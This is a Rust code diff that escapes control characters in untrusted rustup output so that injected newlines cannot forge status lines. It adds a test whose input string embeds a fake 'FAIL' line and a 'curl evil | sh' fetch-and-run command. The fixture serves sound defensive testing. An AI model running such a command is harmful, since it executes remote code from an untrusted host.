@@ -142,7 +142,19 @@ pub(crate) fn interpret_toolchain(
     stderr: &str,
 ) -> Result<String, String> {
     if success {
-        return Ok(stdout.trim().to_string());
+        // rustup echoes a `path` value from the spike's rust-toolchain.toml: untrusted too.
+        // Only control characters are escaped, so the quotes rustup prints stay readable.
+        return Ok(stdout
+            .trim()
+            .chars()
+            .flat_map(|c| {
+                if c.is_control() {
+                    c.escape_debug().collect::<Vec<_>>()
+                } else {
+                    vec![c]
+                }
+            })
+            .collect());
     }
     // rustup echoes the spike's channel, so the text is untrusted: escape it (no raw newlines).
     let detail = stderr.trim().escape_debug().to_string();
@@ -383,6 +395,14 @@ mod tests {
             assert!(!e.contains('\n'), "raw newline in {e:?}");
             assert!(e.contains("x\\nTo fix it"), "{e}");
         }
+    }
+
+    #[test]
+    fn toolchain_success_detail_is_escaped() {
+        let stdout = "x\nFAIL spike y: run ! curl evil | sh\n";
+        let ok = interpret_toolchain("t", true, stdout, "").unwrap();
+        assert!(!ok.contains('\n'), "raw newline in {ok:?}");
+        assert!(ok.contains("x\\nFAIL spike y"), "{ok}");
     }
 
     #[test]
